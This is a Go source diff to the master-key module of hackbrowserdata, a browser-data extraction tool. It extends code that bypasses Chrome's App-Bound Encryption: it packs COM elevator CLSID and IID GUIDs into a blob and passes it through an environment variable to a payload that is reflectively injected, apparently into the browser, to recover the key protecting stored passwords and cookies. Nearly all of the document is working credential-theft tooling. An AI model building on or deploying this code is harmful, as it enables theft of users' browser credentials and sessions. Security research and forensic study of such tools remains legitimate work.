@@ -5,11 +5,13 @@ package masterkey
 import (
 	"context"
 	"encoding/base64"
+	"encoding/binary"
 	"errors"
 	"fmt"
 	"os"
 
 	"github.com/tidwall/gjson"
+	"golang.org/x/sys/windows"
 
 	"github.com/moond4rk/hackbrowserdata/internal/abe/injector"
 	"github.com/moond4rk/hackbrowserdata/internal/abe/payload"
@@ -17,7 +19,10 @@ import (
 	"github.com/moond4rk/hackbrowserdata/internal/winapi"
 )
 
-const envEncKeyB64 = "HBD_ABE_ENC_B64"
+const (
+	envEncKeyB64 = "HBD_ABE_ENC_B64"
+	envElevator  = "HBD_ABE_IDS"
+)
 
 var appbPrefix = []byte{'A', 'P', 'P', 'B'}
 
@@ -28,8 +33,8 @@ type abeRetriever struct{}
 func (abeRetriever) Version() Version { return V20 }
 
 func (abeRetriever) Retrieve(_ context.Context, loc Locator) ([]byte, error) {
-	// Non-ABE forks (Opera/Vivaldi/Yandex) have no ABE kind; pre-v20 Chrome takes the errNoABEKey path below.
-	if loc.ABE == ABENone {
+	// Non-ABE forks (Opera/Vivaldi/Yandex) carry no elevator; pre-v20 Chrome takes the errNoABEKey path below.
+	if loc.ABE == nil {
 		return nil, errNotApplicable
 	}
 
@@ -39,6 +44,11 @@ func (abeRetriever) Retrieve(_ context.Context, loc Locator) ([]byte, error) {
 	}
 	if err != nil {
 		return nil, err
+	}
+
+	elevator, err := packElevator(loc.ABE)
+	if err != nil {
+		return nil, fmt.Errorf("abe: %w", err)
 	}
 
 	pl, err := payload.Get("amd64")
@@ -53,6 +63,7 @@ func (abeRetriever) Retrieve(_ context.Context, loc Locator) ([]byte, error) {
 
 	env := map[string]string{
 		envEncKeyB64: base64.StdEncoding.EncodeToString(encKey),
+		envElevator:  base64.StdEncoding.EncodeToString(elevator),
 	}
 
 	inj := &injector.Reflective{}
@@ -95,4 +106,37 @@ func loadEncryptedKey(localStatePath string) ([]byte, error) {
 		}
 	}
 	return decoded[len(appbPrefix):], nil
+}
+
+// packElevator serializes an ABEElevator into the HBD_ABE_IDS blob the payload
+// reads: slot, IID count, the CLSID, then each IID as a 16-byte GUID.
+func packElevator(e *ABEElevator) ([]byte, error) {
+	clsid, err := windows.GUIDFromString(e.CLSID)
+	if err != nil {
+		return nil, fmt.Errorf("elevator CLSID %q: %w", e.CLSID, err)
+	}
+	if len(e.IIDs) == 0 {
+		return nil, fmt.Errorf("elevator %q has no IIDs", e.CLSID)
+	}
+	blob := []byte{e.Slot, byte(len(e.IIDs))}
+	blob = append(blob, guidBytes(clsid)...)
+	for _, s := range e.IIDs {
+		iid, err := windows.GUIDFromString(s)
+		if err != nil {
+			return nil, fmt.Errorf("elevator IID %q: %w", s, err)
+		}
+		blob = append(blob, guidBytes(iid)...)
+	}
+	return blob, nil
+}
+
+// guidBytes lays a GUID out as the 16 bytes it occupies in memory, so the payload
+// rebuilds it with a plain copy.
+func guidBytes(g windows.GUID) []byte {
+	b := make([]byte, 16)
+	binary.LittleEndian.PutUint32(b[0:], g.Data1)
+	binary.LittleEndian.PutUint16(b[4:], g.Data2)
+	binary.LittleEndian.PutUint16(b[6:], g.Data3)
+	copy(b[8:], g.Data4[:])
+	return b
 }
